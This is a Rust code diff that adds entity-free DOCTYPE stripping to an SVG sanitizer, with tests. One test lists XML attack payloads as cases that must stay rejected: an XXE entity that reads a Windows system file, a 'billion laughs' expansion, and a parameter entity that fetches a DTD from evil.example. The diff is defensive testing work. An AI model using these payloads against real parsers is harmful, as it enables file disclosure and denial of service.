@@ -1,6 +1,7 @@
 use crate::tile_pyramid::MAX_DECODE_DIMENSION;
 use omniview_core::AppError;
 use roxmltree::{Document, Node};
+use std::borrow::Cow;
 
 const XLINK_NS: &str = "http://www.w3.org/1999/xlink";
 const MAX_SVG_NODES: usize = 200_000;
@@ -278,8 +279,82 @@ fn check_svg_nesting_depth(text: &str) -> Result<(), AppError> {
     Ok(())
 }
 
+/// Removes a prolog `<!DOCTYPE ...>` that declares no entities, so the DTD-rejecting
+/// parser accepts ordinary exported SVGs: Inkscape, Illustrator, Graphviz and matplotlib
+/// all emit the W3C public identifier. Nothing is fetched or expanded; the declaration
+/// sits outside the root element and the sanitizer re-serializes from its allowlist.
+///
+/// A DTD that declares `<!ENTITY` is left in place and therefore stays rejected by the
+/// parser: entity expansion is the mechanism behind XXE and "billion laughs" payloads.
+fn strip_harmless_doctype(text: &str) -> Cow<'_, str> {
+    const KEYWORD: &[u8] = b"<!doctype";
+    let bytes = text.as_bytes();
+
+    // Only whitespace, `<?...?>` and `<!--...-->` may precede the DOCTYPE in the prolog.
+    let mut pos = 0usize;
+    let start = loop {
+        while bytes.get(pos).is_some_and(u8::is_ascii_whitespace) {
+            pos += 1;
+        }
+        let rest = &bytes[pos..];
+        if rest.starts_with(b"<?") {
+            match text[pos..].find("?>") {
+                Some(end) => pos += end + 2,
+                None => return Cow::Borrowed(text),
+            }
+        } else if rest.starts_with(b"<!--") {
+            match text[pos..].find("-->") {
+                Some(end) => pos += end + 3,
+                None => return Cow::Borrowed(text),
+            }
+        } else if rest.len() > KEYWORD.len()
+            && rest[..KEYWORD.len()].eq_ignore_ascii_case(KEYWORD)
+            && rest[KEYWORD.len()].is_ascii_whitespace()
+        {
+            break pos;
+        } else {
+            return Cow::Borrowed(text);
+        }
+    };
+
+    // The declaration ends at the first `>` outside quotes and outside `[...]`.
+    let mut quote: Option<u8> = None;
+    let mut bracket_depth = 0usize;
+    let mut end: Option<usize> = None;
+    for (idx, &b) in bytes.iter().enumerate().skip(start + KEYWORD.len()) {
+        if let Some(q) = quote {
+            if b == q {
+                quote = None;
+            }
+            continue;
+        }
+        match b {
+            b'"' | b'\'' => quote = Some(b),
+            b'[' => bracket_depth += 1,
+            b']' => bracket_depth = bracket_depth.saturating_sub(1),
+            b'>' if bracket_depth == 0 => {
+                end = Some(idx + 1);
+                break;
+            }
+            _ => {}
+        }
+    }
+    let Some(end) = end else {
+        return Cow::Borrowed(text);
+    };
+    if text[start..end].to_ascii_lowercase().contains("<!entity") {
+        return Cow::Borrowed(text);
+    }
+
+    let mut cleaned = String::with_capacity(text.len() - (end - start));
+    cleaned.push_str(&text[..start]);
+    cleaned.push_str(&text[end..]);
+    Cow::Owned(cleaned)
+}
+
 pub fn sanitize_svg(raw: &[u8]) -> Result<(Vec<u8>, u32, u32), AppError> {
-    let text = decode_svg_text(raw)?;
+    let decoded = decode_svg_text(raw)?;
+    let text = strip_harmless_doctype(&decoded);
     check_svg_nesting_depth(&text)?;
 
     let doc = Document::parse(&text)
@@ -846,5 +921,86 @@ mod tests {
         }
         let (_, w, h) = sanitize_svg(&utf16).expect("utf16 svg");
         assert_eq!((w, h), (96, 96));
+    }
+
+    const SVG_BODY: &str = r##"<svg xmlns="http://www.w3.org/2000/svg" width="40" height="30" viewBox="0 0 40 30"><rect width="40" height="30" fill="#3366cc"/></svg>"##;
+
+    #[test]
+    fn accepts_exported_svgs_whose_prolog_carries_an_entity_free_doctype() {
+        let (baseline, _, _) = sanitize_svg(SVG_BODY.as_bytes()).expect("svg without doctype");
+        let prologs = [
+            // Inkscape / Illustrator / Graphviz / matplotlib.
+            concat!(
+                "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"no\"?>\n",
+                "<!-- Generator: Adobe Illustrator 16.0.0, SVG Export Plug-In -->\n",
+                "<!DOCTYPE svg PUBLIC \"-//W3C//DTD SVG 1.1//EN\" ",
+                "\"http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd\">\n",
+            ),
+            "<!DOCTYPE svg>\n",
+            "\u{feff}<?xml version=\"1.0\"?>\r\n<!doctype svg SYSTEM 'svg11.dtd'>\r\n",
+            // An internal subset is fine as long as it declares no entities; `>` and `]`
+            // inside quotes must not end the declaration early.
+            "<!DOCTYPE svg [\n  <!ATTLIST svg note CDATA \"a > b ] c\">\n]>\n",
+        ];
+        for prolog in prologs {
+            let doc = format!("{prolog}{SVG_BODY}");
+            let (clean, w, h) = sanitize_svg(doc.as_bytes())
+                .unwrap_or_else(|e| panic!("{prolog:?} must open: {e:?}"));
+            assert_eq!((w, h), (40, 30), "{prolog:?}");
+            assert_eq!(
+                clean, baseline,
+                "{prolog:?} must sanitize to the same bytes"
+            );
+            let lower = String::from_utf8(clean).unwrap().to_ascii_lowercase();
+            assert!(!lower.contains("doctype"));
+        }
+
+        // UTF-16 input goes through the same prolog handling after decoding.
+        let doc =
+            format!("<!DOCTYPE svg PUBLIC \"-//W3C//DTD SVG 1.1//EN\" \"svg11.dtd\">{SVG_BODY}");
+        let mut utf16 = vec![0xFF, 0xFE];
+        for unit in doc.encode_utf16() {
+            utf16.extend_from_slice(&unit.to_le_bytes());
+        }
+        assert_eq!(sanitize_svg(&utf16).expect("utf16 doctype").0, baseline);
+    }
+
+    #[test]
+    fn keeps_rejecting_doctypes_that_declare_entities() {
+        let payloads = [
+            // External entity (XXE).
+            r#"<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><text>&xxe;</text></svg>"#,
+            // Nested internal entities ("billion laughs").
+            r#"<!DOCTYPE svg [<!ENTITY a "aaaaaaaaaa"><!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;"><!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;">]><svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><text>&c;</text></svg>"#,
+            // Parameter entity pulling an external DTD.
+            r#"<!DOCTYPE svg [<!ENTITY % ext SYSTEM "http://evil.example/x.dtd"> %ext;]><svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"/>"#,
+            // Declared but unused entities are rejected as well: the DTD is never parsed.
+            r#"<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "svg11.dtd" [<!ENTITY ns_ai "http://ns.adobe.com/AdobeIllustrator/10.0/">]><svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"/>"#,
+        ];
+        for payload in payloads {
+            assert!(
+                matches!(strip_harmless_doctype(payload), Cow::Borrowed(_)),
+                "entity-declaring DTD must be left for the parser to reject"
+            );
+            assert!(sanitize_svg(payload.as_bytes()).is_err(), "{payload}");
+        }
+    }
+
+    #[test]
+    fn doctype_stripping_only_touches_the_prolog() {
+        // Text that merely looks like a DOCTYPE inside the document is content, not prolog.
+        let body = r##"<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><desc><![CDATA[<!DOCTYPE svg>]]></desc><rect width="5" height="5"/></svg>"##;
+        assert!(matches!(strip_harmless_doctype(body), Cow::Borrowed(_)));
+        assert!(sanitize_svg(body.as_bytes()).is_ok());
+
+        // Malformed prologs are left untouched for the parser to judge.
+        for broken in [
+            "<!DOCTYPE svg PUBLIC \"unterminated",
+            "<!DOCTYPEsvg><svg/>",
+            "<?xml version=\"1.0\"",
+            "<!-- never closed <!DOCTYPE svg><svg/>",
+        ] {
+            assert!(matches!(strip_harmless_doctype(broken), Cow::Borrowed(_)));
+        }
     }
 }
